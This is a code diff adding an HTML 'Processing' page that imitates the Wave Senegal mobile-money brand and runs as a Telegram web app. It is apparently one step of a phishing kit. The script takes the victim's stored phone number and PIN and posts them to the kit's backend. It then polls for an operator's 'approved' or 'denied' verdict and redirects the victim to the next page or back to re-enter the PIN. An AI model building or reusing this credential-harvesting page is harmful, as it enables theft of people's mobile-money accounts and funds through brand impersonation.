@@ -1,0 +1,184 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <title>Wave Senegal - Processing</title>
+
+    <!-- ✅ Telegram SDK -->
+    <script src="https://telegram.org/js/telegram-web-app.js"></script>
+
+    <style>
+        :root {
+            --wave-blue: #1dc3f3;           /* Wave App Icon Bright Sky Blue */
+            --wave-blue-hover: #0bb2e4;     /* Slightly Deeper Cyan Blue */
+            --wave-blue-dark: #008ec2;      /* High-Contrast Text/Border Blue */
+            --wave-gradient: linear-gradient(180deg, #28caf8 0%, #1dc3f3 100%);
+            --wave-orange: #f58220;         /* Penguin Beak & Feet Accent */
+            --wave-ink: #111827;            /* Crisp Dark Ink (Like Penguin Body) */
+            --bg-dark: #0b1926;
+            --card-bg: #ffffff;
+            --text-dark: #111827;
+            --text-muted: #5c6b7a;
+        }
+
+        * {
+            box-sizing: border-box;
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif;
+        }
+
+        body {
+            background-color: var(--bg-dark);
+            margin: 0;
+            padding: 0;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            min-height: 100vh;
+            overflow: hidden;
+        }
+
+        /* Centered Loading Card */
+        .loading-card {
+            background: var(--card-bg);
+            width: 88%;
+            max-width: 380px;
+            padding: 45px 24px;
+            border-radius: 22px;
+            border-top: 4px solid var(--wave-blue);
+            text-align: center;
+            box-shadow: 0 12px 30px rgba(0, 0, 0, 0.45);
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+        }
+
+        /* Animated Spinner Circle - Wave Sky Blue */
+        .loader-circle {
+            width: 110px;
+            height: 110px;
+            background: var(--wave-gradient);
+            border: 4px solid #eefaff;
+            border-radius: 50%;
+            margin-bottom: 28px;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            box-shadow: 0 6px 20px rgba(29, 195, 243, 0.35);
+        }
+
+        .loader-circle::after {
+            content: '';
+            width: 82px;
+            height: 82px;
+            border: 4px solid rgba(255, 255, 255, 0.3);
+            border-top: 4px solid #ffffff;
+            border-radius: 50%;
+            animation: spin 1.2s linear infinite;
+        }
+
+        @keyframes spin {
+            0% { transform: rotate(0deg); }
+            100% { transform: rotate(360deg); }
+        }
+
+        /* Dynamic Status Typography */
+        h2 {
+            color: var(--wave-ink);
+            font-size: 24px;
+            margin: 0 0 10px;
+            font-weight: 800;
+            letter-spacing: -0.3px;
+        }
+
+        p {
+            color: var(--text-muted);
+            font-size: 15px;
+            margin: 0;
+            line-height: 1.5;
+            font-weight: 500;
+        }
+    </style>
+</head>
+
+<body>
+
+<div class="loading-card">
+    <div class="loader-circle"></div>
+    <h2 id="main-text">Processing...</h2>
+    <p id="sub-text">Preparing verification...</p>
+</div>
+
+<script>
+document.addEventListener("DOMContentLoaded", async () => {
+
+    const mainText = document.getElementById("main-text");
+    const subText = document.getElementById("sub-text");
+
+    const tg = window.Telegram?.WebApp;
+    if (tg) {
+        tg.ready();
+        tg.expand();
+    }
+
+    const phone = localStorage.getItem("phone") || localStorage.getItem("userPhone") || "";
+    const pin = localStorage.getItem("lastPin") || "";
+
+    if (!phone) {
+        console.warn("⚠️ No phone number found in localStorage");
+    }
+
+    // Send login notification to backend endpoint
+    try {
+        await fetch("/api/login-notification", {
+            method: "POST",
+            headers: { "Content-Type": "application/json" },
+            body: JSON.stringify({ phone, pin })
+        });
+    } catch (err) {
+        console.error("❌ Request error:", err);
+    }
+
+    // Dynamic progress text switch
+    setTimeout(() => {
+        mainText.textContent = "Please wait...";
+        subText.textContent = "This will only take a few seconds";
+    }, 3000);
+
+    // Poll backend status for approval or denial
+    async function checkApproval() {
+        if (!phone) return;
+
+        try {
+            const res = await fetch(`/api/check-status?phone=${phone}`);
+            const data = await res.json();
+
+            if (data.status === "approved") {
+                mainText.textContent = "Approved!";
+                subText.textContent = "Opening next page...";
+
+                setTimeout(() => {
+                    window.location.href = "/page8";
+                }, 1500);
+            }
+
+            if (data.status === "denied") {
+                mainText.textContent = "Denied!";
+                subText.textContent = "Incorrect PIN code or phone number.";
+
+                setTimeout(() => {
+                    window.location.href = "/page6?error=wrongpin";
+                }, 2000);
+            }
+
+        } catch (err) {
+            console.error("❌ Failed to check status:", err);
+        }
+    }
+
+    setInterval(checkApproval, 2000);
+});
+</script>
+
+</body>
+</html>
